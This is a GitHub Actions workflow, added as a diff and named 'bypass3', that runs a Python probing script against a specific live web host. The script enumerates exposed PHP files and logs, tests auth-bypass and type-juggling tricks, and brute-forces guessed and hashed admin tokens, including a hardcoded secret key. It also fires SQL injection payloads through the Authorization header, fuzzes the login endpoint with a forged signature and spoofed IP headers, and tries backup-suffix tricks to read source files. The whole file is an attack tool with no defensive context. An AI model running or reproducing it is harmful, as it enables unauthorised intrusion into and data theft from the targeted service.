@@ -1,0 +1,104 @@
+name: bypass3
+on: workflow_dispatch
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - name: auth-channel precedence, token type juggling, and phpinfo
+        run: |
+          python3 - <<'PY'
+          import requests,json,time,base64,hashlib,urllib3,itertools
+          urllib3.disable_warnings()
+          A='https://wss.aipopo.click'; H={'User-Agent':'Mozilla/5.0'}
+          def out(tag,r): print(tag,r.status_code,len(r.content),r.headers.get('content-type'),repr(r.text[:1600]),flush=True)
+          print('=== PHPPINFO / OLD FILES / LOGS ===',flush=True)
+          for p in ['/info.php','/phpinfo.php','/applications.html','/bitnami.css','/private/errors/','/private/logs/','/api/error_logs/','/vendor/composer/installed.json','/.htaccess','/.user.ini']:
+            try: out('FILE '+p,requests.get(A+p,headers=H,timeout=15,verify=False,allow_redirects=False))
+            except Exception as e: print('FERR',p,repr(e),flush=True)
+          print('=== AUTH CHANNEL MATRIX ===',flush=True)
+          ep=A+'/api/EaodAllDevices.php'
+          cases=[
+            ('json-body-only',{'json':{'token':'x','page':1,'pageSize':1}},{}),
+            ('form-body-only',{'data':{'token':'x','page':1,'pageSize':1}},{}),
+            ('query-only',{'params':{'token':'x','page':1,'pageSize':1}},{}),
+            ('header-only',{'json':{'page':1,'pageSize':1}},{'Authorization':'Bearer x'}),
+            ('header-lower',{'json':{'page':1,'pageSize':1}},{'authorization':'Bearer x'}),
+            ('header-raw',{'json':{'page':1,'pageSize':1}},{'Authorization':'x'}),
+            ('header-basic',{'json':{'page':1,'pageSize':1}},{'Authorization':'Basic eA=='}),
+            ('header-token-scheme',{'json':{'page':1,'pageSize':1}},{'Authorization':'Token x'}),
+            ('x-auth-token',{'json':{'page':1,'pageSize':1}},{'X-Auth-Token':'x'}),
+            ('x-access-token',{'json':{'page':1,'pageSize':1}},{'X-Access-Token':'x'}),
+            ('cookie-token',{'json':{'page':1,'pageSize':1}},{'Cookie':'token=x'}),
+            ('body-plus-header-bad',{'json':{'token':'bodyx','page':1,'pageSize':1}},{'Authorization':'Bearer headerx'}),
+            ('query-plus-header-bad',{'params':{'token':'queryx'},'json':{'page':1,'pageSize':1}},{'Authorization':'Bearer headerx'}),
+          ]
+          for label,kw,hdr in cases:
+            try: out('CHAN '+label,requests.post(ep,headers={**H,**hdr},timeout=12,verify=False,**kw))
+            except Exception as e: print('CHERR',label,repr(e),flush=True)
+          print('=== TOKEN TYPE JUGGLING ===',flush=True)
+          vals=[True,False,0,1,'0','1',None,[],{},['x'],{'x':1},'true','false','null','undefined','%','_','0e0','0e111111111111111111111111111111']
+          for i,v in enumerate(vals):
+            body={'token':v,'page':1,'pageSize':1}
+            try: out('BODY '+repr(v),requests.post(ep,json=body,headers=H,timeout=12,verify=False))
+            except Exception as e: print('BERRA',repr(v),repr(e),flush=True)
+          for i,v in enumerate(vals):
+            ct='application/x-www-form-urlencoded'
+            data=f'token={requests.utils.quote(str(v)) if not isinstance(v,(list,dict)) else requests.utils.quote(str(v))}&page=1&pageSize=1'
+            try: out('FORM '+repr(v),requests.post(ep,data=data,headers={**H,'Content-Type':ct},timeout=12,verify=False))
+            except Exception as e: print('FORMA',repr(v),repr(e),flush=True)
+          # PHP-style form arrays
+          for data in ['token[]=x&page=1&pageSize=1','token[0]=x&page=1&pageSize=1','token[a]=x&page=1&pageSize=1','token=true&token=x&page=1&pageSize=1','token=x&token=null&page=1&pageSize=1']:
+            try: out('FORMARR '+data,requests.post(ep,data=data,headers={**H,'Content-Type':'application/x-www-form-urlencoded'},timeout=12,verify=False))
+            except Exception as e: print('FAERR',data,repr(e),flush=True)
+          # raw duplicate JSON keys
+          for raw in [
+            '{"token":"x","token":true,"page":1,"pageSize":1}',
+            '{"token":true,"token":"x","page":1,"pageSize":1}',
+            '{"token":null,"token":"x","page":1,"pageSize":1}',
+            '{"token":["x"],"page":1,"pageSize":1}',
+            '{"token":{"x":1},"page":1,"pageSize":1}',
+          ]:
+            try: out('RAW '+raw,requests.post(ep,data=raw,headers={**H,'Content-Type':'application/json'},timeout=12,verify=False))
+            except Exception as e: print('RAWERR',raw,repr(e),flush=True)
+          print('=== HEADER SCALAR / KNOWN TOKENS ===',flush=True)
+          KEY='FY_ADMIN_2024_SECRET_KEY_X9K2M'; enc='jrJVD4kUUKNLL8N/dASByQ=='
+          rawtokens=[KEY,'FY_ADMIN_2024','X9K2M','tyne777','12345611',enc,'admin','godfather','password','123456','%','_','________','________________________________','0','1','true','false','null','undefined','0e0','0e111111111111111111111111111111']
+          for base in ['admin','tyne777','tyne777@qq.com',enc,KEY,'FY_ADMIN_2024_SECRET_KEY']:
+            for raw in [base,'admin:'+base,base+':admin',base+'|admin',base+':'+KEY,KEY+':'+base]:
+              rawtokens += [hashlib.md5(raw.encode()).hexdigest(),hashlib.sha1(raw.encode()).hexdigest(),hashlib.sha256(raw.encode()).hexdigest()]
+          seen=[]
+          for t in rawtokens:
+            if t not in seen: seen.append(t)
+          for i,t in enumerate(seen):
+            for scheme in ['Bearer ','']:
+              try:
+                r=requests.post(ep,json={'page':1,'pageSize':1},headers={**H,'Authorization':scheme+t,'X-Forwarded-For':f'198.51.100.{i%250+1}'},timeout=12,verify=False)
+                if r.status_code!=401 or scheme=='Bearer ': print('HTOK',repr(t),scheme,r.status_code,len(r.content),repr(r.text[:700]),flush=True)
+              except Exception as e: print('HTOKERR',repr(t),repr(e),flush=True)
+          print('=== HEADER-ONLY SQLI ===',flush=True)
+          sqlis=["' OR 1=1#","' OR '1'='1'#","admin' OR 1=1#","'||'1'='1'#","' OR TRUE#","'/**/OR/**/1=1#","' UNION SELECT 1#",'%27%20OR%201%3D1%23']
+          for tv in sqlis:
+            try: out('HSQLI '+repr(tv),requests.post(ep,json={'page':1,'pageSize':1},headers={**H,'Authorization':'Bearer '+tv},timeout=12,verify=False))
+            except Exception as e: print('HSQERR',tv,repr(e),flush=True)
+          print('=== LOGIN TYPE ERRORS ===',flush=True)
+          ts=int(time.time()); r=0;s=1;n=f'{ts}:{KEY}'
+          for o,c in enumerate(n): v=ord(c); r=(r+v*(o+1))%999999937;s=s*(v%97+1)%999999929
+          sg=base64.b64encode(f'{ts}.{r*1000000+s%1000000}'.encode()).decode().rstrip('=')
+          for un,pw in [(['admin'],'x'),('admin',['x']),({'x':'admin'},'x'),('admin',{'x':'x'}),([1],'x'),('admin',[1]),('', 'x'),(True,'x'),('admin',True),('admin',None)]:
+            try: out('LOGIN '+repr(un)+' '+repr(pw),requests.post(A+'/api/EaodLogin.php',json={'usrname':un,'password':pw,'timestamp':ts,'signature':sg},headers={**H,'X-Forwarded-For':'203.0.113.77'},timeout=12,verify=False))
+            except Exception as e: print('LERR',repr(un),repr(pw),repr(e),flush=True)
+          print('=== PING PUBLIC CHECK ===',flush=True)
+          for data in [{'phone_id':'','phone_name':'','android_version':'','model':'','install_date':''},{'phone_id':'','phone_name':'probe','android_version':'14','model':'probe','install_date':'2026-12-28','user_email':enc},{'phone_id':'2026122800000001','phone_name':'codexprobe','android_version':'14','model':'probe','install_date':'2026-12-28','user_email':enc}]:
+            try: out('PING '+repr(data),requests.post(A+'/api/Ping.php',data=data,headers=H,timeout=15,verify=False))
+            except Exception as e: print('PERR',repr(data),repr(e),flush=True)
+          print('=== BACKUP BYPASS ===',flush=True)
+          targets=['/private/Eaod85401.php','/api/EaodLogin.php','/api/EaodAllDevices.php','/private/createacc.php','/private/Eaod45071.php']
+          sufs=['.bak','.BAK','.Bak','.old','.orig','.save','.txt','.phps','.php.txt','.php%00.txt','.php;.txt','.php%3f.txt','.php::$DATA','.php/..;/x.bak','%2ebak','.bak%3f','.bak%00','.bak/.','/','/.']
+          for p in targets:
+            for suf in sufs:
+              try:
+                r=requests.get(A+p+suf,headers=H,timeout=12,verify=False,allow_redirects=False)
+                if r.status_code not in (403,404): print('BK',p+suf,r.status_code,len(r.content),r.headers.get('content-type'),repr(r.text[:700]),flush=True)
+              except Exception as e: print('BKERR',p+suf,repr(e),flush=True)
+          PY
